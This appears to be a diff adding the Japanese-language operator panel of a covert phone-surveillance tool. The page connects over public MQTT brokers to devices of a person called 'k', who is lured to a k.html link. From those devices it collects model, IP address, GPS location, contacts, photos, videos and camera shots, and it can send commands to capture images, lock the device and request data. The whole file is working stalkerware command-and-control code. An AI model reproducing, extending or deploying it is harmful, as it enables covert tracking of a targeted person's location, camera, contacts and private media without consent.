@@ -1,0 +1,400 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>デバイスモニター</title>
+<style>
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:#0e0f11;color:#e9eae8;font:14px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI","Hiragino Sans","Noto Sans JP",sans-serif;min-height:100vh}
+header{display:flex;align-items:center;gap:12px;padding:11px 16px;border-bottom:1px solid #1d1f23;position:sticky;top:0;background:#0e0f11;z-index:20}
+.brand{font-weight:700;font-size:14px;letter-spacing:.02em}
+#conn{font-size:12px;color:#7c828b;border:1px solid #23262b;padding:2px 9px;border-radius:999px}
+#conn.ok{color:#6ee7a0;border-color:#1f3a2a}
+.sess{margin-left:auto;font-size:12px;color:#6b7178}
+.sess b{color:#c9ccd1;font-family:ui-monospace,Menlo,monospace}
+main{display:flex;align-items:flex-start;min-height:calc(100vh - 48px)}
+#side{width:252px;flex:none;border-right:1px solid #1d1f23;padding:12px 10px;min-height:calc(100vh - 48px);position:sticky;top:48px}
+.side-t{font-size:11px;color:#6b7178;letter-spacing:.1em;padding:2px 6px 8px}
+.empty{color:#5d636b;font-size:12px;padding:6px}
+.dev{padding:9px 10px;border-radius:10px;cursor:pointer;border:1px solid transparent;margin-bottom:4px}
+.dev:hover{background:#15171a}
+.dev.sel{background:#171a1f;border-color:#2a2f37}
+.dn{display:flex;align-items:center;gap:7px;font-weight:600;font-size:13px}
+.dot{width:8px;height:8px;border-radius:50%;display:inline-block;flex:none}
+.dot.online{background:#4ade80;box-shadow:0 0 8px #4ade8080}
+.dot.locked{background:#fbbf24;box-shadow:0 0 8px #fbbf2480}
+.dot.offline{background:#4b5058}
+.pill{font-size:10px;font-weight:600;padding:1px 7px;border-radius:999px;margin-left:auto}
+.pill.online{background:#123021;color:#6ee7a0}
+.pill.locked{background:#33290c;color:#fbbf24}
+.pill.offline{background:#1b1d21;color:#8a9099}
+.ds{font-size:11px;color:#7b818a;margin-top:3px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.sfoot{margin-top:14px;padding:10px;border-top:1px solid #1d1f23;font-size:11px;color:#6b7178;line-height:1.7}
+.sfoot b{color:#c9ccd1;font-family:ui-monospace,Menlo,monospace}
+#main{flex:1;min-width:0;padding:16px 18px 40px}
+.hint{color:#7b818a;padding:30px 6px;line-height:1.9}
+.hh{display:flex;gap:12px;align-items:flex-start;flex-wrap:wrap;margin-bottom:12px}
+.hname{font-size:16px;font-weight:700;display:flex;align-items:center;gap:8px}
+.hsub{font-size:12px;color:#7b818a;margin-top:2px}
+.btns{display:flex;gap:6px;flex-wrap:wrap;margin-top:10px}
+button{font:inherit;font-size:12.5px;background:#1a1d22;color:#dfe2e6;border:1px solid #2a2e35;border-radius:9px;padding:7px 11px;cursor:pointer}
+button:hover{background:#22262d}
+button:active{transform:translateY(1px)}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(300px,1fr));gap:12px}
+.card{background:#131518;border:1px solid #1f2227;border-radius:12px;padding:12px 14px;margin-bottom:12px;min-width:0}
+.card h3{margin:0 0 9px;font-size:12px;color:#8b9199;font-weight:600;letter-spacing:.08em}
+table{width:100%;border-collapse:collapse}
+td{padding:3px 0;vertical-align:top;font-size:12.5px;word-break:break-word}
+td.k{color:#7b818a;width:96px;white-space:nowrap;padding-right:8px}
+.mono{font-family:ui-monospace,Menlo,monospace;font-size:11.5px}
+.na{color:#5d636b;font-size:12.5px}
+.map{display:inline-block;margin-top:8px;color:#8ab4ff;text-decoration:none;font-size:12px}
+.gal{display:flex;flex-wrap:wrap;gap:8px}
+.mi{position:relative;width:96px;height:96px;border-radius:9px;overflow:hidden;background:#1b1e22;cursor:pointer;flex:none}
+.mi img,.mi video{width:100%;height:100%;object-fit:cover;display:block}
+.mi .tag{position:absolute;left:5px;bottom:4px;font-size:9px;background:#0009;color:#fff;padding:1px 5px;border-radius:5px;backdrop-filter:blur(4px)}
+.cl{max-height:260px;overflow:auto}
+.cl div.row{display:flex;gap:8px;padding:5px 0;border-bottom:1px solid #1b1e22;font-size:12.5px}
+.cl .nm{font-weight:600;min-width:90px}
+.cl .tl{color:#8b9199;font-family:ui-monospace,Menlo,monospace;font-size:11.5px}
+.live img{width:100%;max-width:420px;border-radius:10px;display:block}
+#toast{position:fixed;left:50%;bottom:22px;transform:translateX(-50%);background:#22262d;border:1px solid #333941;color:#e9eae8;font-size:12px;padding:7px 14px;border-radius:999px;opacity:0;transition:opacity .25s;pointer-events:none;z-index:60}
+#toast.on{opacity:1}
+#lb{position:fixed;inset:0;background:#000e;z-index:70;display:flex;align-items:center;justify-content:center;padding:20px}
+#lb[hidden]{display:none}
+#lb img,#lb video{max-width:100%;max-height:100%;border-radius:8px}
+@media(max-width:760px){main{flex-direction:column}#side{width:100%;position:static;min-height:0;border-right:0;border-bottom:1px solid #1d1f23}#main{padding:12px}}
+</style>
+</head>
+<body>
+<header>
+  <div class="brand">&#9673; デバイスモニター</div>
+  <div id="conn">接続中…</div>
+  <div class="sess">session: <b id="sess"></b></div>
+</header>
+<main>
+  <aside id="side"></aside>
+  <section id="main"></section>
+</main>
+<div id="lb" hidden></div>
+<div id="toast"></div>
+<script>
+(function(){
+'use strict';
+var q = new URLSearchParams(location.search);
+var S = (q.get('s') || 'kj7x9q2m').replace(/[^A-Za-z0-9_-]/g, '');
+var SD = 'un/' + S + '/d/';
+var $ = function(s){ return document.querySelector(s); };
+var AL = 'abcdefghijkmnpqrstuvwxyz23456789';
+var BROKERS = ['wss://broker.emqx.io:8084/mqtt', 'wss://broker.hivemq.com:8884/mqtt'];
+var LABEL = { online: 'オンライン', locked: 'ロック中', offline: 'オフライン' };
+var CMDL = { shot: '撮影', cam: 'カメラ切替', camstart: 'カメラ起動', lock: 'ロック', unlock: 'ロック解除', info: '端末情報を要求', geo: '位置情報を要求', contacts: '連絡先を要求', photos: '写真・動画の選択を要求', ping: '疎通確認' };
+var client = null, conn = false, bi = 0, errs = 0;
+var devs = {}, order = [], sel = null, blobs = {}, jch = {}, raf = 0;
+var sigGal = '', sigCam = '', sigCon = '', tT = 0;
+
+function rnd(n){ var a = new Uint8Array(n); crypto.getRandomValues(a); var o = ''; for (var i = 0; i < n; i++) o += AL[a[i] % AL.length]; return o; }
+function esc(s){ return String(s == null ? '' : s).replace(/[&<>"]/g, function(c){ return ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' })[c]; }); }
+function ago(t){ if (!t) return '-'; var s = Math.floor((Date.now() - t) / 1000); if (s < 5) return 'たった今'; if (s < 60) return s + '秒前'; if (s < 3600) return Math.floor(s / 60) + '分前'; return Math.floor(s / 3600) + '時間前'; }
+function fmtSize(n){ n = +n || 0; if (n < 1024) return n + 'B'; if (n < 1048576) return Math.round(n / 1024) + 'KB'; return (n / 1048576).toFixed(1) + 'MB'; }
+
+function loadLib(cb){
+  if (window.mqtt) return cb();
+  var urls = ['https://cdn.jsdelivr.net/npm/mqtt@5/dist/mqtt.min.js', 'https://unpkg.com/mqtt@5/dist/mqtt.min.js'];
+  (function next(i){
+    if (i >= urls.length) return;
+    var s = document.createElement('script');
+    s.src = urls[i]; s.async = true;
+    s.onload = function(){ cb(); };
+    s.onerror = function(){ next(i + 1); };
+    document.head.appendChild(s);
+  })(0);
+}
+function setConn(t, ok){ var e = $('#conn'); if (!e) return; e.textContent = t; e.className = ok ? 'ok' : ''; }
+
+function connect(){
+  var url = BROKERS[bi % BROKERS.length];
+  try { if (client) client.end(true); } catch (e) {}
+  setConn('接続中…', false);
+  try { client = mqtt.connect(url, { clientId: 'h' + rnd(8), keepalive: 30, clean: true, reconnectPeriod: 4000, connectTimeout: 9000 }); }
+  catch (e) { setTimeout(connect, 2500); return; }
+  client.on('connect', function(){ conn = true; errs = 0; setConn('オンライン', true); client.subscribe(SD + '#', { qos: 1 }); });
+  client.on('close', function(){ conn = false; setConn('切断', false); });
+  client.on('offline', function(){ conn = false; setConn('切断', false); });
+  client.on('error', function(){ conn = false; errs++; setConn('エラー', false); if (errs >= 2) { errs = 0; bi++; setTimeout(connect, 1500); } });
+  client.on('message', onMsg);
+}
+
+function ensureDev(id){
+  if (!devs[id]) { devs[id] = { id: id, last: 0, info: null, bat: null, ip: null, geo: null, contacts: null, media: [], stat: null, locked: false, mediaStat: null }; order.push(id); }
+  return devs[id];
+}
+function status(d){
+  if (Date.now() - d.last > 45000) return 'offline';
+  return d.locked ? 'locked' : 'online';
+}
+
+function onMsg(topic, payload){
+  var p = topic.split('/');
+  if (p[2] !== 'd' || p.length < 5) return;
+  var id = p[3], kind = p[4];
+  var d = ensureDev(id);
+  d.last = Date.now();
+  if (kind === 'msg') {
+    var m;
+    try { m = JSON.parse(payload.toString()); } catch (e) { return; }
+    handleMsg(d, m);
+  } else if (kind === 'blob') {
+    var cid = p[5], idx = +p[6];
+    if (!blobs[cid]) blobs[cid] = { chunks: [], meta: null };
+    blobs[cid].chunks[idx] = new Uint8Array(payload);
+  }
+  if (!sel) { sel = id; buildShell(); }
+  schedule();
+}
+
+function handleMsg(d, m){
+  if (m.t === 'jc') {
+    var b = jch[m.cid];
+    if (!b) { b = jch[m.cid] = { parts: new Array(m.n), got: 0, n: m.n }; }
+    if (b.parts[m.i] === undefined) { b.parts[m.i] = m.d; b.got++; }
+    if (b.got === b.n) { var s = b.parts.join(''); delete jch[m.cid]; try { handleMsg(d, JSON.parse(s)); } catch (e) {} }
+    return;
+  }
+  switch (m.t) {
+    case 'info': d.info = m; break;
+    case 'bat': d.bat = m; break;
+    case 'ip': d.ip = m; break;
+    case 'geo': d.geo = m; break;
+    case 'contacts': d.contacts = m; break;
+    case 'stat': d.stat = m; d.locked = !!m.locked; break;
+    case 'media':
+      if (!blobs[m.cid]) blobs[m.cid] = { chunks: [], meta: null };
+      blobs[m.cid].meta = m; break;
+    case 'media_done': finishMedia(m.cid, 0); break;
+    case 'media_err': if (blobs[m.cid]) delete blobs[m.cid]; break;
+    case 'media_start': d.mediaStat = { total: m.total }; break;
+    case 'media_end': d.mediaStat = null; break;
+  }
+}
+
+function finishMedia(cid, tries){
+  var b = blobs[cid];
+  if (!b) return;
+  if (!b.meta) { if (tries < 8) setTimeout(function(){ finishMedia(cid, tries + 1); }, 400); return; }
+  delete blobs[cid];
+  var d = devs[b.meta.from] || ensureDev(b.meta.from);
+  var total = 0, i;
+  for (i = 0; i < b.chunks.length; i++) if (b.chunks[i]) total += b.chunks[i].length;
+  var out = new Uint8Array(total), o = 0;
+  for (i = 0; i < b.chunks.length; i++) if (b.chunks[i]) { out.set(b.chunks[i], o); o += b.chunks[i].length; }
+  var url = URL.createObjectURL(new Blob([out], { type: b.meta.mime || 'application/octet-stream' }));
+  d.media.push({ cid: cid, url: url, kind: b.meta.kind, name: b.meta.name, size: total, tag: b.meta.tag, ts: Date.now() });
+  schedule();
+}
+
+function schedule(){ if (raf) return; raf = requestAnimationFrame(function(){ raf = 0; render(); }); }
+
+function renderSide(){
+  var h = '<div class="side-t">デバイス</div>';
+  if (!order.length) h += '<div class="empty">まだ接続がありません</div>';
+  order.forEach(function(id, i){
+    var d = devs[id], st = status(d);
+    h += '<div class="dev' + (sel === id ? ' sel' : '') + '" data-id="' + esc(id) + '">'
+      + '<div class="dn"><span class="dot ' + st + '"></span>端末' + (i + 1) + '<span class="pill ' + st + '">' + LABEL[st] + '</span></div>'
+      + '<div class="ds">' + esc(d.info && d.info.model ? d.info.model : id) + ' ・ ' + (d.media.filter(function(x){ return x.tag !== 'cam'; }).length) + 'メディア</div></div>';
+  });
+  h += '<div class="sfoot">session <b>' + esc(S) + '</b><br>kに送るURL末尾に <b>?s=' + esc(S) + '</b></div>';
+  $('#side').innerHTML = h;
+}
+
+function buildShell(){
+  $('#main').innerHTML = '<div id="hd"></div>'
+    + '<div class="grid">'
+    + '<div class="card" id="c-info"></div>'
+    + '<div class="card" id="c-geo"></div>'
+    + '<div class="card" id="c-cam"></div>'
+    + '<div class="card" id="c-contacts"></div>'
+    + '</div>'
+    + '<div class="card" id="c-gallery"></div>';
+  sigCam = ''; sigGal = ''; sigCon = '';
+}
+
+function fillHead(){
+  var d = devs[sel], st = status(d), si = d.stat || {};
+  var h = '<div class="hh"><div><div class="hname">端末' + (order.indexOf(sel) + 1) + ' <span class="pill ' + st + '">' + LABEL[st] + '</span></div>'
+    + '<div class="hsub">' + esc(d.info && d.info.model ? d.info.model : sel) + ' ・ ID ' + esc(sel) + ' ・ 最終通信 ' + ago(d.last)
+    + ' ・ カメラ:' + (si.cam === 'environment' ? '背面' : '前面') + (si.camok ? '(作動中)' : '(停止)') + '</div></div></div>'
+    + '<div class="btns">'
+    + '<button data-c="shot">📷 撮影</button>'
+    + '<button data-c="cam">🔄 カメラ切替</button>'
+    + '<button data-c="camstart">⏺ カメラ起動</button>'
+    + '<button data-c="lock">🔒 ロック</button>'
+    + '<button data-c="unlock">🔓 ロック解除</button>'
+    + '<button data-c="info">ℹ 端末情報</button>'
+    + '<button data-c="geo">📍 位置情報</button>'
+    + '<button data-c="contacts">👥 連絡先</button>'
+    + '<button data-c="photos">🖼 写真・動画</button>'
+    + '<button data-c="ping">📡 疎通確認</button>'
+    + '</div>';
+  $('#hd').innerHTML = h;
+}
+
+function kv(k, v){ return v ? '<tr><td class="k">' + k + '</td><td>' + v + '</td></tr>' : ''; }
+
+function fillInfo(){
+  var d = devs[sel], i = d.info || {}, b = d.bat || {}, ip = d.ip || {};
+  var h = '<h3>端末情報</h3><table>';
+  h += kv('モデル', esc(i.model));
+  h += kv('UA', '<span class="mono">' + esc(i.ua) + '</span>');
+  h += kv('プラットフォーム', esc(i.platform));
+  h += kv('言語', esc(i.lang + ((i.langs && i.langs !== i.lang) ? ' (' + i.langs + ')' : '')));
+  h += kv('タイムゾーン', esc(i.tz) + (i.tzoff != null ? ' (UTC' + (i.tzoff >= 0 ? '+' : '') + i.tzoff + ')' : ''));
+  h += kv('画面', esc(i.screen) + ' / ' + esc(i.win) + ' / DPR ' + esc(i.dpr));
+  h += kv('コア数', esc(i.cores));
+  h += kv('メモリ', i.mem ? i.mem + ' GB' : '');
+  h += kv('タッチ', esc(i.touch));
+  h += kv('回線', esc(i.net));
+  h += kv('バッテリー', b.level != null ? esc(b.level) + '%' + (b.charging ? ' (充電中)' : '') : '');
+  h += kv('IP', esc(ip.ip) + (ip.isp ? ' / ' + esc(ip.isp) : '') + (ip.city ? '<br>' + esc(ip.city + ', ' + ip.region + ', ' + ip.country) : ''));
+  h += kv('Cookie', i.cookie ? '有効' : '');
+  h += kv('取得時刻', i.ts ? esc(new Date(i.ts).toLocaleString('ja-JP')) : '');
+  h += '</table>';
+  if (!d.info) h += '<div class="na">未取得</div>';
+  $('#c-info').innerHTML = h;
+}
+
+function fillGeo(){
+  var d = devs[sel], g = d.geo;
+  var h = '<h3>位置情報</h3>';
+  if (g && g.ok) {
+    h += '<table>' + kv('緯度', esc(g.lat.toFixed(6))) + kv('経度', esc(g.lng.toFixed(6))) + kv('精度', esc(Math.round(g.acc)) + ' m')
+      + (g.alt != null ? kv('高度', esc(Math.round(g.alt)) + ' m') : '') + kv('時刻', esc(new Date(g.ts).toLocaleString('ja-JP'))) + '</table>'
+      + '<a class="map" target="_blank" rel="noopener" href="https://www.google.com/maps?q=' + g.lat + ',' + g.lng + '">Google マップで開く</a>';
+  } else if (g) {
+    h += '<div class="na">取得失敗: ' + esc(g.err) + '</div>';
+  } else {
+    h += '<div class="na">未取得</div>';
+  }
+  $('#c-geo').innerHTML = h;
+}
+
+function fillCam(){
+  var d = devs[sel];
+  var list = d.media.filter(function(x){ return x.tag === 'cam'; });
+  var last = list[list.length - 1];
+  var s = last ? last.cid : 'none';
+  if (s === sigCam) return;
+  sigCam = s;
+  var h = '<h3>カメラ</h3>';
+  if (last) h += '<div class="live"><img src="' + last.url + '" alt=""></div><div class="na" style="margin-top:6px">' + list.length + ' 枚 ・ 最新 ' + esc(new Date(last.ts).toLocaleTimeString('ja-JP')) + '</div>';
+  else h += '<div class="na">まだ撮影されていません</div>';
+  $('#c-cam').innerHTML = h;
+}
+
+function fillContacts(){
+  var d = devs[sel], c = d.contacts;
+  var s = c ? ((c.ok ? 'ok' : 'no') + (c.count || 0) + (c.err || '')) : 'none';
+  if (s === sigCon) return;
+  sigCon = s;
+  var h = '<h3>連絡先</h3>';
+  if (!c) h += '<div class="na">未取得（Android Chrome のみ対応）</div>';
+  else if (!c.ok) h += '<div class="na">取得できません: ' + esc(c.err) + '</div>';
+  else {
+    h += '<div class="na" style="margin-bottom:6px">' + esc(c.count) + ' 件</div><div class="cl">';
+    (c.list || []).forEach(function(x){
+      h += '<div class="row"><div class="nm">' + esc(x.n || '(無名)') + '</div><div><div class="tl">' + esc((x.tel || []).join(' / ')) + '</div><div class="tl">' + esc((x.mail || []).join(' / ')) + '</div></div></div>';
+    });
+    h += '</div>';
+  }
+  $('#c-contacts').innerHTML = h;
+}
+
+function fillGallery(){
+  var d = devs[sel];
+  var list = d.media.filter(function(x){ return x.tag !== 'cam'; }).slice().reverse();
+  var s = list.map(function(x){ return x.cid; }).join(',');
+  if (s === sigGal) return;
+  sigGal = s;
+  var h = '<h3>写真・動画 ' + (list.length ? '(' + list.length + ')' : '') + '</h3>';
+  if (d.mediaStat) h += '<div class="na">k側で処理中: ' + d.mediaStat.total + ' 件</div>';
+  if (!list.length) h += '<div class="na">まだ受信していません（k側で「写真・動画」を選んでもらう必要があります）</div>';
+  else {
+    h += '<div class="gal">';
+    list.forEach(function(x){
+      h += '<div class="mi" data-cid="' + x.cid + '">'
+        + (x.kind === 'video' ? '<video src="' + x.url + '" muted playsinline preload="metadata"></video>' : '<img src="' + x.url + '" loading="lazy" alt="">')
+        + '<span class="tag">' + (x.kind === 'video' ? '動画' : '写真') + ' ' + fmtSize(x.size) + '</span></div>';
+    });
+    h += '</div>';
+  }
+  $('#c-gallery').innerHTML = h;
+}
+
+function render(){
+  renderSide();
+  if (!sel) {
+    $('#main').innerHTML = '<div class="hint">kさんに <b>k.html?s=' + esc(S) + '</b> のURLを開いてもらうと、ここに端末が表示されます。</div>';
+    return;
+  }
+  if (!$('#hd')) buildShell();
+  fillHead(); fillInfo(); fillGeo(); fillCam(); fillContacts(); fillGallery();
+}
+
+function selDev(id){
+  if (!devs[id]) return;
+  sel = id; buildShell(); render();
+}
+
+function toast(msg){
+  var e = $('#toast'); if (!e) return;
+  e.textContent = msg; e.classList.add('on');
+  clearTimeout(tT); tT = setTimeout(function(){ e.classList.remove('on'); }, 1300);
+}
+
+function cmd(c){
+  if (!sel || !client || !conn) { toast('未接続'); return; }
+  var o = { c: c };
+  if (c === 'cam') { var d = devs[sel]; o.mode = (d.stat && d.stat.cam === 'user') ? 'environment' : 'user'; }
+  try { client.publish('un/' + S + '/h/' + sel, JSON.stringify(o), { qos: 1 }); } catch (e) {}
+  toast((CMDL[c] || c) + ' を送信');
+}
+
+function openLb(cid){
+  var d = devs[sel]; if (!d) return;
+  var m = null;
+  d.media.forEach(function(x){ if (x.cid === cid) m = x; });
+  if (!m) return;
+  var lb = $('#lb');
+  lb.innerHTML = m.kind === 'video'
+    ? '<video src="' + m.url + '" controls autoplay playsinline></video>'
+    : '<img src="' + m.url + '" alt="">';
+  lb.hidden = false;
+}
+
+document.addEventListener('click', function(e){
+  var t = e.target;
+  if (!t || !t.closest) return;
+  var lb = t.closest('#lb');
+  if (lb) { lb.hidden = true; lb.innerHTML = ''; return; }
+  var b = t.closest('[data-c]');
+  if (b) { cmd(b.getAttribute('data-c')); return; }
+  var dv = t.closest('.dev');
+  if (dv) { selDev(dv.getAttribute('data-id')); return; }
+  var mi = t.closest('.mi');
+  if (mi) { openLb(mi.getAttribute('data-cid')); return; }
+});
+
+setInterval(function(){ render(); }, 5000);
+
+loadLib(function(){
+  var e = $('#sess'); if (e) e.textContent = S;
+  connect();
+  render();
+});
+})();
+</script>
+</body>
+</html>
